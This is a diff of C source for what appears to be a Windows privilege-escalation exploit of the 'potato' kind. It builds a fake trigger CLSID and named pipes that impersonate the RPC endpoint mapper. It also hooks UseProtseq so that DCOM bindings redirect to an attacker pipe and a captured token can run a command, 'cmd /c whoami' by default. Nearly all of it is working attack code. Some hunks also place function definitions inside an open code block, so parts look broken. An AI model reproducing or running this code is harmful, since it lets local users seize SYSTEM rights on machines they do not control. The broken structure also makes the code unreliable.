@@ -352,6 +352,190 @@ static void parse_args_text(char* text, int text_len, char** out_cmd, int* out_c
 	 int i;
  
 	 seed ^= ptr_seed * 0x9e3779b9UL;
+	 seed ^= seed >> 15;
+	 seed *= 0x85ebca6bUL;
+	 seed ^= seed >> 13;
+	 if (!seed) seed = 0x4f1bbcdcUL;
+ 
+	 r = next_rng_value(&seed);
+	 trigger_clsid.Data1 = r;
+ 
+	 r = next_rng_value(&seed);
+	 trigger_clsid.Data2 = (USHORT)(r & 0xffff);
+ 
+	 r = next_rng_value(&seed);
+	 trigger_clsid.Data3 = (USHORT)(r & 0xffff);
+ 
+	 for (i = 0; i < 8; i++) {
+		 if ((i & 3) == 0)
+			 r = next_rng_value(&seed);
+		 trigger_clsid.Data4[i] = (BYTE)((r >> ((i & 3) * 8)) & 0xff);
+	 }
+ 
+	 append_hex_fixed_ascii(clsid_ascii, &pos, trigger_clsid.Data1, 8);
+	 clsid_ascii[pos++] = '-';
+	 append_hex_fixed_ascii(clsid_ascii, &pos, trigger_clsid.Data2, 4);
+	 clsid_ascii[pos++] = '-';
+	 append_hex_fixed_ascii(clsid_ascii, &pos, trigger_clsid.Data3, 4);
+	 clsid_ascii[pos++] = '-';
+	 append_hex_fixed_ascii(clsid_ascii, &pos, trigger_clsid.Data4[0], 2);
+	 append_hex_fixed_ascii(clsid_ascii, &pos, trigger_clsid.Data4[1], 2);
+	 clsid_ascii[pos++] = '-';
+	 for (i = 2; i < 8; i++)
+		 append_hex_fixed_ascii(clsid_ascii, &pos, trigger_clsid.Data4[i], 2);
+	 clsid_ascii[pos] = '\0';
+ 
+	 MultiByteToWideChar(CP_ACP, 0, clsid_ascii, -1, trigger_clsid_w, (int)(sizeof(trigger_clsid_w) / sizeof(trigger_clsid_w[0])));
+	LOGI( "[*] init_trigger_clsid: %s\n", clsid_ascii);
+ }
+ 
+ static void build_pipe_strings(const char* requested_name, int requested_len, const void* seed_ptr)
+ {
+	 static const char default_name[] = "ChienPota";
+	 const char server_prefix[] = "\\\\.\\pipe\\";
+	 const char server_suffix[] = "\\pipe\\epmapper";
+	 const char client_prefix[] = "ncacn_np:localhost/pipe/";
+	 const char client_suffix[] = "[\\pipe\\epmapper]";
+	 const char client_extra_prefix[] = "ncacn_ip_tcp:";
+	 int name_len;
+	 int i, pos = 0;
+	 char name_buf[48];
+	 char server_ascii[128];
+	 char client_ascii[128];
+	 char client_extra_ascii[128];
+	 int server_len = 0;
+	 int client_len = 0;
+	 int client_extra_len = 0;
+	 (void)seed_ptr;
+ 
+	 if (requested_name && requested_len > 0) {
+		 for (i = 0; i < requested_len && pos < (int)sizeof(name_buf) - 1; i++) {
+			 char c = requested_name[i];
+			 if ((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') ||
+				 (c >= '0' && c <= '9') || c == '-' || c == '_' || c == '.') {
+				 name_buf[pos++] = c;
+			 } else {
+				 name_buf[pos++] = '_';
+			 }
+		 }
+	 } else {
+		 for (i = 0; default_name[i] && pos < (int)sizeof(name_buf) - 1; i++)
+			 name_buf[pos++] = default_name[i];
+	 }
+	 name_buf[pos] = '\0';
+ 
+	 for (i = 0; name_buf[i] && i < (int)sizeof(current_pipe_name) - 1; i++)
+		 current_pipe_name[i] = name_buf[i];
+	 current_pipe_name[i] = '\0';
+ 
+	 for (i = 0; server_prefix[i] && server_len < (int)sizeof(server_ascii) - 1; i++)
+		 server_ascii[server_len++] = server_prefix[i];
+	 for (i = 0; name_buf[i] && server_len < (int)sizeof(server_ascii) - 1; i++)
+		 server_ascii[server_len++] = name_buf[i];
+	 for (i = 0; server_suffix[i] && server_len < (int)sizeof(server_ascii) - 1; i++)
+		 server_ascii[server_len++] = server_suffix[i];
+	 server_ascii[server_len] = '\0';
+ 
+	 for (i = 0; client_prefix[i] && client_len < (int)sizeof(client_ascii) - 1; i++)
+		 client_ascii[client_len++] = client_prefix[i];
+	 for (i = 0; name_buf[i] && client_len < (int)sizeof(client_ascii) - 1; i++)
+		 client_ascii[client_len++] = name_buf[i];
+	 for (i = 0; client_suffix[i] && client_len < (int)sizeof(client_ascii) - 1; i++)
+		 client_ascii[client_len++] = client_suffix[i];
+	 client_ascii[client_len] = '\0';
+ 
+	 for (i = 0; client_extra_prefix[i] && client_extra_len < (int)sizeof(client_extra_ascii) - 1; i++)
+		 client_extra_ascii[client_extra_len++] = client_extra_prefix[i];
+	 for (i = 0; name_buf[i] && client_extra_len < (int)sizeof(client_extra_ascii) - 1; i++)
+		 client_extra_ascii[client_extra_len++] = name_buf[i];
+	 client_extra_ascii[client_extra_len] = '\0';
+ 
+	 MultiByteToWideChar(CP_ACP, 0, server_ascii, -1, server_pipe, (int)(sizeof(server_pipe) / sizeof(server_pipe[0])));
+	 MultiByteToWideChar(CP_ACP, 0, client_ascii, -1, client_pipe, (int)(sizeof(client_pipe) / sizeof(client_pipe[0])));
+	 MultiByteToWideChar(CP_ACP, 0, client_extra_ascii, -1, client_pipe_extra, (int)(sizeof(client_pipe_extra) / sizeof(client_pipe_extra[0])));
+	LOGI(
+		"[*] build_pipe_strings: requested_len=%d seed=%p name=%s\n",
+		requested_len, seed_ptr, current_pipe_name);
+	LOGI( "[*] build_pipe_strings: server=%ls\n", server_pipe);
+	LOGI( "[*] build_pipe_strings: client=%ls\n", client_pipe);
+	LOGI( "[*] build_pipe_strings: client_extra=%ls\n", client_pipe_extra);
+ }
+ 
+ /* Forward */
+ static int use_protseq_hook_impl(void* ppdsaNewBindings, void* ppdsaNewSecurity);
+ typedef int (WINAPI *fn_use_protseq4)(void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq5)(void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq6)(void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq7)(void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq8)(void*, void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq9)(void*, void*, void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq10)(void*, void*, void*, void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq11)(void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq12)(void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq13)(void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*);
+ typedef int (WINAPI *fn_use_protseq14)(void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*, void*);
+ 
+ static int WINAPI hook4(void* p0, void* p1, void* p2, void* p3) { return use_protseq_hook_impl(p2, p3); }
+ static int WINAPI hook5(void* p0, void* p1, void* p2, void* p3, void* p4) { return use_protseq_hook_impl(p3, p4); }
+ static int WINAPI hook6(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5) { return use_protseq_hook_impl(p4, p5); }
+ static int WINAPI hook7(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6) { return use_protseq_hook_impl(p5, p6); }
+ static int WINAPI hook8(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7) { return use_protseq_hook_impl(p6, p7); }
+ static int WINAPI hook9(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7, void* p8) { return use_protseq_hook_impl(p7, p8); }
+ static int WINAPI hook10(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7, void* p8, void* p9) { return use_protseq_hook_impl(p8, p9); }
+ static int WINAPI hook11(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7, void* p8, void* p9, void* p10) { return use_protseq_hook_impl(p9, p10); }
+ static int WINAPI hook12(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7, void* p8, void* p9, void* p10, void* p11) { return use_protseq_hook_impl(p10, p11); }
+ static int WINAPI hook13(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7, void* p8, void* p9, void* p10, void* p11, void* p12) { return use_protseq_hook_impl(p11, p12); }
+ static int WINAPI hook14(void* p0, void* p1, void* p2, void* p3, void* p4, void* p5, void* p6, void* p7, void* p8, void* p9, void* p10, void* p11, void* p12, void* p13) { return use_protseq_hook_impl(p12, p13); }
+ 
+ static int use_protseq_hook_impl(void* ppdsaNewBindings, void* ppdsaNewSecurity)
+ {
+	 const WCHAR* endpoints[] = { client_pipe, client_pipe_extra };
+	 int entry_size = 3;
+	 if (!ppdsaNewBindings) return -1;
+	 int memory_size;
+	 size_t i, j;
+	 short* pdsa;
+	 (void)ppdsaNewSecurity;
+ 
+	 for (i = 0; i < sizeof(endpoints) / sizeof(endpoints[0]); i++)
+		 entry_size += (int)(wcslen(endpoints[i]) + 1);
+	 memory_size = entry_size * (int)sizeof(short) + 10;
+	 pdsa = (short*)CoTaskMemAlloc((SIZE_T)memory_size);
+	 if (!pdsa) return -1;
+	 memset(pdsa, 0, (size_t)memory_size);
+ 
+	 {
+		 int offset = 0;
+		 *(short*)((char*)pdsa + offset) = (short)entry_size;
+		 offset += 2;
+		 *(short*)((char*)pdsa + offset) = (short)(entry_size - 2);
+		 offset += 2;
+		 for (i = 0; i < sizeof(endpoints) / sizeof(endpoints[0]); i++) {
+			 const WCHAR* ep = endpoints[i];
+			 for (j = 0; ep[j]; j++) {
+				 *(short*)((char*)pdsa + offset) = (short)ep[j];
+				 offset += 2;
+			 }
+			 offset += 2;
+		 }
+	 }
+ 
+	 *(void**)((char*)ppdsaNewBindings) = pdsa;
+	 return 0;
+ }
+ 
+ static void* get_hook_func(void)
+ {
+	 void* tbl[15];
+	 tbl[4]  = (void*)hook4;
+	 tbl[5]  = (void*)hook5;
+	 tbl[6]  = (void*)hook6;
+	 tbl[7]  = (void*)hook7;
+	 tbl[8]  = (void*)hook8;
+	 tbl[9]  = (void*)hook9;
+	 tbl[10] = (void*)hook10;
+	 tbl[11] = (void*)hook11;
+	 tbl[12] = (void*)hook12;
 	 tbl[13] = (void*)hook13;
 	 tbl[14] = (void*)hook14;
 	 if (use_protseq_param_count >= 4 && use_protseq_param_count <= 14)
@@ -1268,190 +1452,6 @@ static FakeClassFactory fake_cf;
 	 }
  
 	 {
-
-static void resolve_command_and_pipe(char* args, int length, char** out_cmd, int* out_cmd_len, char** out_pipe, int* out_pipe_len)
-{
-	char* cmd_str = NULL;
-	int cmd_len = 0;
-	char* pipe_name = NULL;
-	int pipe_len = 0;
-	int cmd_is_option_only = 0;
-	char default_cmd[] = {'c','m','d',' ','/',  'c',' ','w','h','o','a','m','i','\0'};
-
-	if (out_cmd) *out_cmd = NULL;
-	if (out_cmd_len) *out_cmd_len = 0;
-	if (out_pipe) *out_pipe = NULL;
-	if (out_pipe_len) *out_pipe_len = 0;
-
-	parse_args_text(args, length, &cmd_str, &cmd_len, &pipe_name, &pipe_len);
-	if (!pipe_name || pipe_len <= 0) {
-		pipe_name = NULL;
-		pipe_len = 0;
-	}
-	if (cmd_str && cmd_len > 0 &&
-		cmd_str[0]=='n' && cmd_str[1]=='u' && cmd_str[2]=='l' && cmd_str[3]=='l' &&
-		(cmd_len == 4 || (cmd_len == 5 && cmd_str[4] == '\0'))) {
-		cmd_str = NULL;
-		cmd_len = 0;
-	}
-	if ((!pipe_name || pipe_len <= 0) && cmd_str && cmd_len > 0) {
-		char* parsed_cmd = NULL;
-		int parsed_cmd_len = 0;
-		char* parsed_pipe = NULL;
-		int parsed_pipe_len = 0;
-		parse_command_and_pipe_text(cmd_str, cmd_len, &parsed_cmd, &parsed_cmd_len, &parsed_pipe, &parsed_pipe_len);
-		if (parsed_pipe && parsed_pipe_len > 0) {
-			pipe_name = parsed_pipe;
-			pipe_len = parsed_pipe_len;
-			cmd_str = parsed_cmd;
-			cmd_len = parsed_cmd_len;
-		}
-	}
-	if (cmd_str && cmd_len > 0 &&
-		(ascii_token_equals(cmd_str, cmd_len, "-pipe") ||
-		 ascii_token_equals(cmd_str, cmd_len, "-cmd"))) {
-		cmd_is_option_only = 1;
-	}
-	if (args && length > 0 && ((!cmd_str || cmd_len <= 0) || cmd_is_option_only)) {
-		char* p = args;
-		int l = length;
-		int k;
-		char* raw_cmd = NULL;
-		int raw_cmd_len = 0;
-		while (l > 0 && (*p == ' ' || *p == '\t')) { p++; l--; }
-		if (l > 5 && p[0]=='-' && p[1]=='c' && p[2]=='m' && p[3]=='d' && p[4]==' ') {
-			p += 5; l -= 5;
-			while (l > 0 && (*p == ' ' || *p == '\t')) { p++; l--; }
-		}
-		while (l > 0 && (p[l-1] == '\0' || p[l-1] == ' ' || p[l-1] == '\t' || p[l-1] == '\r' || p[l-1] == '\n')) l--;
-		if (l == 4 &&
-			(p[0] == 'n' || p[0] == 'N') &&
-			(p[1] == 'u' || p[1] == 'U') &&
-			(p[2] == 'l' || p[2] == 'L') &&
-			(p[3] == 'l' || p[3] == 'L')) {
-			l = 0;
-		}
-		if (l > 0) { raw_cmd = p; raw_cmd_len = l; }
-		for (k = 0; k + 6 < l; k++) {
-			if (p[k] == '-' && p[k+1] == 'p' && p[k+2] == 'i' && p[k+3] == 'p' && p[k+4] == 'e' &&
-				(p[k+5] == ' ' || p[k+5] == '\t')) {
-				char* q = p + k + 6;
-				int m = l - (k + 6);
-				while (m > 0 && (*q == ' ' || *q == '\t')) { q++; m--; }
-				while (m > 0 && (q[m-1] == '\0' || q[m-1] == ' ' || q[m-1] == '\t' || q[m-1] == '\r' || q[m-1] == '\n')) m--;
-				if (m > 0) { pipe_name = q; pipe_len = m; }
-				break;
-			}
-		}
-		if (!cmd_str || cmd_len <= 0 || cmd_is_option_only) {
-			if (raw_cmd_len > 0) {
-				cmd_str = raw_cmd;
-				cmd_len = raw_cmd_len;
-			} else {
-				cmd_str = NULL;
-				cmd_len = 0;
-			}
-		}
-	}
-	if (!cmd_str || cmd_len <= 0) {
-		cmd_str = (char*)default_cmd;
-		cmd_len = (int)sizeof(default_cmd) - 1;
-	}
-	if (cmd_str && cmd_len > 0) {
-		while (cmd_len > 0 &&
-		       (cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n')) {
-			cmd_str++;
-			cmd_len--;
-		}
-		while (cmd_len > 0 &&
-		       (cmd_str[cmd_len - 1] == '\0' || cmd_str[cmd_len - 1] == ' ' ||
-				cmd_str[cmd_len - 1] == '\t' || cmd_str[cmd_len - 1] == '\r' ||
-				cmd_str[cmd_len - 1] == '\n')) {
-			cmd_len--;
-		}
-		while (cmd_len >= 2 &&
-		       ((cmd_str[0] == '"'  && cmd_str[cmd_len - 1] == '"') ||
-				(cmd_str[0] == '\'' && cmd_str[cmd_len - 1] == '\''))) {
-			cmd_str++;
-			cmd_len -= 2;
-			while (cmd_len > 0 &&
-			       (cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n')) {
-				cmd_str++;
-				cmd_len--;
-			}
-			while (cmd_len > 0 &&
-			       (cmd_str[cmd_len - 1] == '\0' || cmd_str[cmd_len - 1] == ' ' ||
-					cmd_str[cmd_len - 1] == '\t' || cmd_str[cmd_len - 1] == '\r' ||
-					cmd_str[cmd_len - 1] == '\n')) {
-				cmd_len--;
-			}
-		}
-	}
-	if (!cmd_str || cmd_len <= 0) {
-		cmd_str = (char*)default_cmd;
-		cmd_len = (int)sizeof(default_cmd) - 1;
-	}
-	if (pipe_name && pipe_len > 0) {
-		while (pipe_len > 0 &&
-		       (pipe_name[0] == ' ' || pipe_name[0] == '\t' || pipe_name[0] == '\r' || pipe_name[0] == '\n')) {
-			pipe_name++;
-			pipe_len--;
-		}
-		while (pipe_len > 0 &&
-		       (pipe_name[pipe_len - 1] == '\0' || pipe_name[pipe_len - 1] == ' ' ||
-				pipe_name[pipe_len - 1] == '\t' || pipe_name[pipe_len - 1] == '\r' ||
-				pipe_name[pipe_len - 1] == '\n')) {
-			pipe_len--;
-		}
-		while (pipe_len >= 2 &&
-		       ((pipe_name[0] == '"'  && pipe_name[pipe_len - 1] == '"') ||
-				(pipe_name[0] == '\'' && pipe_name[pipe_len - 1] == '\''))) {
-			pipe_name++;
-			pipe_len -= 2;
-		}
-		if (pipe_len == 4 &&
-			(pipe_name[0] == 'n' || pipe_name[0] == 'N') &&
-			(pipe_name[1] == 'u' || pipe_name[1] == 'U') &&
-			(pipe_name[2] == 'l' || pipe_name[2] == 'L') &&
-			(pipe_name[3] == 'l' || pipe_name[3] == 'L')) {
-			pipe_name = NULL;
-			pipe_len = 0;
-		}
-	}
-	if (cmd_str && cmd_len > 0 && ascii_token_equals(cmd_str, cmd_len, "-pipe")) {
-		cmd_str = (char*)default_cmd;
-		cmd_len = (int)sizeof(default_cmd) - 1;
-	}
-	if (cmd_len == 5 &&
-		(cmd_str[0] == 't' || cmd_str[0] == 'T') &&
-		(cmd_str[1] == 'o' || cmd_str[1] == 'O') &&
-		(cmd_str[2] == 'k' || cmd_str[2] == 'K') &&
-		(cmd_str[3] == 'e' || cmd_str[3] == 'E') &&
-		(cmd_str[4] == 'n' || cmd_str[4] == 'N')) {
-		cmd_str = (char*)default_cmd;
-		cmd_len = (int)sizeof(default_cmd) - 1;
-	}
-
-	if (out_cmd) *out_cmd = cmd_str;
-	if (out_cmd_len) *out_cmd_len = cmd_len;
-	if (out_pipe) *out_pipe = pipe_name;
-	if (out_pipe_len) *out_pipe_len = pipe_len;
-}
-
-static void print_parsed_args(char* args, int length)
-{
-	char* cmd_str = NULL;
-	int cmd_len = 0;
-	char* pipe_name = NULL;
-	int pipe_len = 0;
-
-	resolve_command_and_pipe(args, length, &cmd_str, &cmd_len, &pipe_name, &pipe_len);
-	printf("cmd=%.*s\n", cmd_len, cmd_str ? cmd_str : "");
-	if (pipe_name && pipe_len > 0)
-		printf("pipe=%.*s\n", pipe_len, pipe_name);
-	else
-		printf("pipe=<default>\n");
-}
 		 DWORD ret_len = 0;
 		 GetTokenInformation(token, TokenType, NULL, 0, &ret_len);
 		 if (ret_len) {
